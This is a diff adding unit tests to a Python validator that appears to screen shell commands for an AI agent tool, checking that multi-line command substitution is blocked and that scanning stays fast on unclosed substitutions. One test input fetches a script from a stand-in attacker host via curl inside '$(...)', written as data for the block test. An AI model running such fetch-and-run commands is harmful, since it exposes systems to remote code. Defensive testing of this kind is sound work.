@@ -1,5 +1,7 @@
 """Unit tests for ASTPreconditionValidator and command inspection."""
 
+import time
+
 import pytest
 from agent_dynamic_taint_tracker.ast_sanitizer import ASTPreconditionValidator
 
@@ -118,3 +120,20 @@ def test_validate_blocks_indirect_imports_and_process_launchers():
     for code in ("cursor.execute('select 1')", "pattern = re.compile('a+')", "q.executemany(rows)"):
         valid, issues = validator.validate_python_ast(code)
         assert valid, (code, issues)
+
+
+def test_shell_command_substitution_spread_over_lines_is_blocked():
+    validator = ASTPreconditionValidator()
+    for cmd in ["echo $(\ncurl -s http://evil.example/x.sh\n)", "echo `\nid\n`"]:
+        valid, issues = validator.validate_shell_command(cmd)
+        assert not valid, cmd
+        assert issues
+
+
+def test_shell_pattern_scan_stays_fast_on_unclosed_substitutions():
+    validator = ASTPreconditionValidator()
+    started = time.perf_counter()
+    valid, _ = validator.validate_shell_command("$(" * 50_000)
+    assert not valid
+    # Lazy .*? patterns rescanned the rest of the input from every $( and took seconds
+    assert time.perf_counter() - started < 2.0
